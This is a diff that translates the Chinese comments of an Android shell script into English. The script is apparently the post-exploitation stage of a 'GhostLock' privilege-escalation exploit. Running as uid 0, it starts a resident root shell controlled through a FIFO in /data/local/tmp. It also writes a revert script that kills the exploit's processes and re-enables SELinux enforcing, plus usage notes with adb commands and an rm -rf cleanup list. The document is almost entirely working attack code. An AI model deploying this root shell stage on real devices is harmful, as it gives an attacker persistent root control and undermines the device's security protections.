@@ -1,25 +1,25 @@
 #!/system/bin/sh
 # ============================================================================
-#  /data/local/tmp/ksud   —— 方案 A′：常驻 root shell + 一键可逆
+#  /data/local/tmp/ksud   -- scheme A': resident root shell + one-shot revert
 #
-#  被 GhostLock 的 root 脚本以 **uid 0** 执行（$KSUD 的第一优先级路径）。
+#  Executed by the GhostLock root script as **uid 0** (first-priority path of $KSUD).
 #
-#  留下：
-#    * /data/local/tmp/.glroot/in      FIFO，我方向它写命令
-#    * /data/local/tmp/.glroot/out     常驻 root shell 的输出
-#    * /data/local/tmp/.glroot/revert.sh  一键还原（由 root shell 执行）
-#    * /data/local/tmp/.glroot/USAGE.txt  使用说明（shell 可读）
+#  Leaves behind:
+#    * /data/local/tmp/.glroot/in      FIFO, we write commands into it
+#    * /data/local/tmp/.glroot/out     output of the resident root shell
+#    * /data/local/tmp/.glroot/revert.sh  one-shot revert (executed by the root shell)
+#    * /data/local/tmp/.glroot/USAGE.txt  usage notes (readable by shell)
 #
-#  安全：.glroot 为 0700 且属主 shell(2000) → 其它 App 因 DAC 无法进入；
-#        不开任何网络端口 → 不存在可被其它进程连上的 root 服务。
+#  Safety: .glroot is 0700 and owned by shell(2000) -> other apps cannot enter due to DAC;
+#          no network port is opened -> there is no root service other processes can connect to.
 #
-#  用法（PC 上）：
-#    读： adb shell 'cat /data/local/tmp/.glroot/out'
-#    写： adb shell 'timeout 2 sh -c "echo \"id\" > /data/local/tmp/.glroot/in"'
-#         （必须加 timeout：若 root shell 已退出，写 FIFO 会永久阻塞）
-#    还原：adb shell 'timeout 2 sh -c "echo \"sh /data/local/tmp/.glroot/revert.sh\" > /data/local/tmp/.glroot/in"'
+#  Usage (on the PC):
+#    read:  adb shell 'cat /data/local/tmp/.glroot/out'
+#    write: adb shell 'timeout 2 sh -c "echo \"id\" > /data/local/tmp/.glroot/in"'
+#           (timeout is mandatory: if the root shell has exited, writing the FIFO blocks forever)
+#    revert: adb shell 'timeout 2 sh -c "echo \"sh /data/local/tmp/.glroot/revert.sh\" > /data/local/tmp/.glroot/in"'
 #
-#  不写系统文件、不改持久化状态、不加载模块。重启后一切消失。
+#  Does not write system files, change persistent state, or load modules. Everything is gone after reboot.
 # ============================================================================
 D=/data/local/tmp/.glroot
 IN="$D/in"
@@ -38,19 +38,19 @@ chmod 600 "$IN" 2>/dev/null
 chown 2000:2000 "$OUT" 2>/dev/null
 chmod 600 "$OUT" 2>/dev/null
 
-# ---------------------------------------------------------------- 一键还原
-# 由常驻 root shell 以 uid 0 执行：撤销本次提权在「权限」层面的一切影响。
+# ---------------------------------------------------------------- one-shot revert
+# Executed by the resident root shell as uid 0: undoes everything this privilege escalation did at the "permission" level.
 cat >"$D/revert.sh" <<'REVERT_EOF'
 #!/system/bin/sh
-# ⚠ 顺序至关重要！
-#   提权后本进程的 SELinux 上下文变成 u:r:kernel:s0。一旦把 enforcing 恢复为 1，
-#   该域在真实策略下几乎无法执行任何**外部命令**（grep/awk/cat 全部被拒），
-#   只剩 shell 内建（echo/kill/case/...）可用。
-#   ⇒ 必须先做完所有需要外部命令的事，**最后**再恢复 enforcing。
+# WARNING: order is critical!
+#   After the escalation this process's SELinux context is u:r:kernel:s0. Once enforcing is restored to 1,
+#   that domain can barely execute any **external command** under the real policy (grep/awk/cat are all denied),
+#   leaving only shell builtins (echo/kill/case/...).
+#   => finish everything that needs external commands FIRST, and restore enforcing **last**.
 echo "[*] revert start  enforcing=$(cat /sys/fs/selinux/enforce 2>/dev/null)"
 
-# ① 仍在 Permissive 下：清掉 exploit 的驻留进程
-#    纯 shell 内建实现，不依赖 ps/grep/awk（避免受域限制）
+# (1) Still under Permissive: clear the exploit's resident processes
+#     Implemented with pure shell builtins, no dependency on ps/grep/awk (to avoid domain restrictions)
 for d in /proc/[0-9]*; do
   p=${d#/proc/}
   n=$(cat "$d/comm" 2>/dev/null)
@@ -59,42 +59,42 @@ for d in /proc/[0-9]*; do
   esac
 done
 
-# ② 恢复 SELinux Enforcing（撤销 W1）。此后只用内建命令。
+# (2) Restore SELinux Enforcing (undoes W1). Only builtins after this point.
 echo 1 >/sys/fs/selinux/enforce 2>/dev/null
 echo "[*] revert: enforcing restored to 1"
 
-# ③ 终止常驻 root shell 自身（撤销 W2）
+# (3) Terminate the resident root shell itself (undoes W2)
 echo "[*] revert: terminating resident root shell (ppid=$PPID)"
 kill -9 $PPID 2>/dev/null
 echo "[*] revert done"
 REVERT_EOF
 chmod 700 "$D/revert.sh" 2>/dev/null
 
-# ---------------------------------------------------------------- 使用说明
+# ---------------------------------------------------------------- usage notes
 cat >"$D/USAGE.txt" <<'USAGE_EOF'
-常驻 root shell 已就绪（uid=0）。
-  执行 root 命令：  echo "<命令>" > /data/local/tmp/.glroot/in
-  查看输出：        cat /data/local/tmp/.glroot/out
-  一键还原 rootless：echo "sh /data/local/tmp/.glroot/revert.sh" > /data/local/tmp/.glroot/in
-  再清理文件：      rm -rf /data/local/tmp/.glroot /data/local/tmp/ghostlock \
-                      /data/local/tmp/ksud /data/local/tmp/houji-*.bin \
-                      /data/local/tmp/corrupt.bin /data/local/tmp/.gl_proof.* \
-                      /data/local/tmp/.ghostlock_*
-写 FIFO 前请加 timeout（root shell 若已退出，写入会阻塞）：
+Resident root shell is ready (uid=0).
+  run a root command:      echo "<command>" > /data/local/tmp/.glroot/in
+  view output:             cat /data/local/tmp/.glroot/out
+  one-shot revert to rootless: echo "sh /data/local/tmp/.glroot/revert.sh" > /data/local/tmp/.glroot/in
+  clean up files afterwards:   rm -rf /data/local/tmp/.glroot /data/local/tmp/ghostlock \
+                       /data/local/tmp/ksud /data/local/tmp/houji-*.bin \
+                       /data/local/tmp/corrupt.bin /data/local/tmp/.gl_proof.* \
+                       /data/local/tmp/.ghostlock_*
+Always add timeout before writing the FIFO (if the root shell has exited, the write blocks):
   timeout 2 sh -c 'echo "id" > /data/local/tmp/.glroot/in'
 USAGE_EOF
 chown 2000:2000 "$D/USAGE.txt" 2>/dev/null
 chmod 600 "$D/USAGE.txt" 2>/dev/null
 
-# ---------------------------------------------------------------- 常驻 root shell
-#   exec 3<>"$IN"：本进程同时持有 FIFO 读写两端 → 写端关闭也不会 EOF 退出
-#   setsid：新会话、无控制终端 → 不受父进程退出/信号组影响，可长期存活
+# ---------------------------------------------------------------- resident root shell
+#   exec 3<>"$IN": this process holds both the read and write ends of the FIFO -> closing the write end does not cause EOF exit
+#   setsid: new session, no controlling terminal -> unaffected by parent exit / signal group, can survive long-term
 setsid /system/bin/sh -c "exec 3<>'$IN'; exec /system/bin/sh <&3 >>'$OUT' 2>&1" \
   </dev/null >/dev/null 2>&1 &
 
 sleep 1
 
-# 自检：写一条命令，确认常驻 shell 真的活着并有 root
+# Self-check: write a command to confirm the resident shell is really alive and has root
 echo 'echo "[gl] resident root shell online: uid=$(id -u) ctx=$(cat /proc/self/attr/current 2>/dev/null)"' >"$IN" 2>/dev/null
 sleep 1
 
